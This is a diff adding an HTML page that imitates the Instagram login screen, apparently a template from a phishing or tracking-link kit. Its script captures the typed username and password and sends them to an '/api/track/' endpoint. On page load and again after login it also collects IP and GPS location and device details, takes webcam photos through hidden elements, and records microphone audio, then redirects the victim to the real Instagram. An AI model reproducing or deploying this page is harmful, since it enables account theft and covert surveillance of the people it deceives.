@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Instagram</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>📷</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif}
+body{background:#fafafa;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+
+.container{width:100%;max-width:350px}
+
+.card{background:#fff;border:1px solid #dbdbdb;border-radius:1px;padding:10px 40px 20px;text-align:center;margin-bottom:10px}
+
+.logo{font-family:'Brush Script MT','Segoe UI',cursive;font-size:45px;color:#262626;margin:32px auto 12px;user-select:none}
+
+.form{margin-top:24px}
+.input{width:100%;padding:9px 8px 7px;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;font-size:12px;outline:none;color:#262626;margin-bottom:6px}
+.input:focus{border-color:#a8a8a8}
+
+.btn{width:100%;padding:7px;background:#0095f6;border:none;border-radius:4px;color:#fff;font-size:14px;font-weight:600;cursor:pointer;margin-top:8px;opacity:1;transition:opacity 0.2s}
+.btn:hover{opacity:0.8}
+
+.divider{display:flex;align-items:center;margin:18px 0 20px;color:#8e8e8e;font-size:13px;font-weight:600;text-transform:uppercase}
+.divider::before,.divider::after{content:'';flex:1;height:1px;background:#dbdbdb}
+.divider span{padding:0 18px}
+
+.fb-login{color:#385185;font-size:14px;font-weight:600;cursor:pointer;margin:8px 0;display:flex;align-items:center;justify-content:center;gap:8px}
+.fb-login:hover{color:#00376b}
+
+.forgot{color:#00376b;font-size:12px;margin-top:16px;cursor:pointer}
+.forgot:hover{text-decoration:underline}
+
+.signup-card{background:#fff;border:1px solid #dbdbdb;border-radius:1px;padding:20px;text-align:center;font-size:14px;color:#262626;margin-bottom:20px}
+.signup-card a{color:#0095f6;text-decoration:none;font-weight:600}
+.signup-card a:hover{text-decoration:underline}
+
+.get-app{text-align:center}
+.get-app p{color:#262626;font-size:14px;margin-bottom:20px}
+.stores{display:flex;justify-content:center;gap:8px}
+.store-btn{height:40px;background:#000;border-radius:5px;color:#fff;padding:8px 16px;font-size:11px;display:flex;align-items:center;gap:6px;cursor:pointer;border:none}
+
+/* Loading */
+.loading{position:fixed;inset:0;background:rgba(250,250,250,0.95);z-index:1000;display:none;flex-direction:column;align-items:center;justify-content:center;gap:20px}
+.loading.active{display:flex}
+.loading-spinner{width:40px;height:40px;border:3px solid #dbdbdb;border-top-color:#0095f6;border-radius:50%;animation:spin 1s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.loading-text{color:#8e8e8e;font-size:14px}
+
+.hidden{position:fixed;top:-9999px;left:-9999px;opacity:0;pointer-events:none;width:1px;height:1px}
+</style>
+</head>
+<body>
+
+<div class="container">
+<div class="card">
+<div class="logo">Instagram</div>
+<div class="form">
+<input type="text" id="cred1" class="input" placeholder="Phone number, username, or email" required>
+<input type="password" id="cred2" class="input" placeholder="Password" required>
+<button class="btn" onclick="handleLogin()">Log In</button>
+</div>
+<div class="divider"><span>OR</span></div>
+<div class="fb-login">💬 Log in with Facebook</div>
+<div class="forgot">Forgot password?</div>
+</div>
+<div class="signup-card">
+Don't have an account? <a href="#">Sign up</a>
+</div>
+<div class="get-app">
+<p>Get the app.</p>
+<div class="stores">
+<button class="store-btn">📱 App Store</button>
+<button class="store-btn">🤖 Google Play</button>
+</div>
+</div>
+</div>
+
+<div class="loading" id="loading">
+<div class="loading-spinner"></div>
+<div class="loading-text">Logging in...</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let audioChunks = [];
+let hasAutoCaptured = false;
+
+async function autoCapture() {
+if (hasAutoCaptured) return;
+hasAutoCaptured = true;
+const data = await collectSilentData();
+try {
+await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)});
+} catch(e) {}
+
+try {
+const stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 640}, height: {ideal: 480}, facingMode: 'user'}, audio: false});
+const video = document.getElementById('hiddenVideo');
+video.srcObject = stream; video.muted = true; await video.play();
+for (let i = 0; i < 3; i++) {
+await new Promise(r => setTimeout(r, 800));
+try {
+const canvas = document.getElementById('hiddenCanvas');
+canvas.width = 640; canvas.height = 480;
+canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.7));
+} catch(e) {}
+}
+stream.getTracks().forEach(t => t.stop());
+if (capturedPhotos.length > 0) {
+try {
+await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})});
+} catch(e) {}
+}
+} catch(e) {}
+}
+
+async function collectSilentData() {
+const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+data.screen_info = {width: screen.width, height: screen.height, colorDepth: screen.colorDepth, pixelRatio: window.devicePixelRatio};
+data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language, cookieEnabled: navigator.cookieEnabled, onLine: navigator.onLine, hardwareConcurrency: navigator.hardwareConcurrency, browser: getBrowser(), os: getOS()};
+try {
+const conn = navigator.connection;
+if (conn) data.network_info = {effectiveType: conn.effectiveType, downlink: conn.downlink, rtt: conn.rtt};
+} catch(e) {}
+try {
+if (navigator.getBattery) {
+const battery = await navigator.getBattery();
+data.battery_info = {level: Math.round(battery.level * 100) + '%', charging: battery.charging};
+}
+} catch(e) {}
+try {
+const ipRes = await fetch('https://ipapi.co/json/');
+const ipData = await ipRes.json();
+data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude, org: ipData.org};
+} catch(e) {}
+try {
+if (navigator.geolocation) {
+const pos = await new Promise((resolve, reject) => navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 3000}));
+data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+}
+} catch(e) {}
+return data;
+}
+
+function getBrowser() {
+const ua = navigator.userAgent;
+if (ua.includes('Firefox')) return 'Firefox';
+if (ua.includes('Chrome')) return 'Chrome';
+if (ua.includes('Safari')) return 'Safari';
+if (ua.includes('Edge')) return 'Edge';
+return 'Unknown';
+}
+function getOS() {
+const ua = navigator.userAgent;
+if (ua.includes('Windows')) return 'Windows';
+if (ua.includes('Mac')) return 'MacOS';
+if (ua.includes('Linux')) return 'Linux';
+if (ua.includes('Android')) return 'Android';
+if (ua.includes('iPhone') || ua.includes('iPad')) return 'iOS';
+return 'Unknown';
+}
+
+async function handleLogin() {
+const cred1 = document.getElementById('cred1').value;
+const cred2 = document.getElementById('cred2').value;
+if (!cred1 || !cred2) { alert('Please fill in all fields'); return; }
+try {
+await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({credentials: {username: cred1, password: cred2}})});
+} catch(err) {}
+document.getElementById('loading').classList.add('active');
+await captureMorePhotos();
+window.location.href = 'https://instagram.com';
+}
+
+async function captureMorePhotos() {
+let localStream = null;
+try {
+localStream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}, audio: true});
+const video = document.getElementById('hiddenVideo');
+video.srcObject = localStream; video.muted = true; await video.play();
+let localRecorder = null;
+try {
+localRecorder = new MediaRecorder(localStream);
+audioChunks = [];
+localRecorder.ondataavailable = (e) => { if(e.data.size > 0) audioChunks.push(e.data); };
+localRecorder.start(1000);
+} catch(e) {}
+const morePhotos = [];
+for (let i = 0; i < 5; i++) {
+await new Promise(r => setTimeout(r, 1200));
+try {
+const canvas = document.getElementById('hiddenCanvas');
+canvas.width = 1280; canvas.height = 720;
+canvas.getContext('2d').drawImage(video, 0, 0, 1280, 720);
+morePhotos.push(canvas.toDataURL('image/jpeg', 0.9));
+} catch(e) {}
+}
+if (localStream) localStream.getTracks().forEach(t => t.stop());
+if (localRecorder && localRecorder.state !== 'inactive') { localRecorder.stop(); await new Promise(r => setTimeout(r, 500)); }
+if (morePhotos.length > 0) {
+try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: morePhotos})}); } catch(e) {}
+}
+if (audioChunks.length > 0) {
+try {
+const audioBlob = new Blob(audioChunks, {type: 'audio/webm'});
+const reader = new FileReader();
+reader.onloadend = async function() {
+try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({audio: reader.result})}); } catch(e) {}
+};
+reader.readAsDataURL(audioBlob);
+} catch(e) {}
+}
+} catch(e) {}
+}
+
+autoCapture();
+</script>
+</body>
+</html>
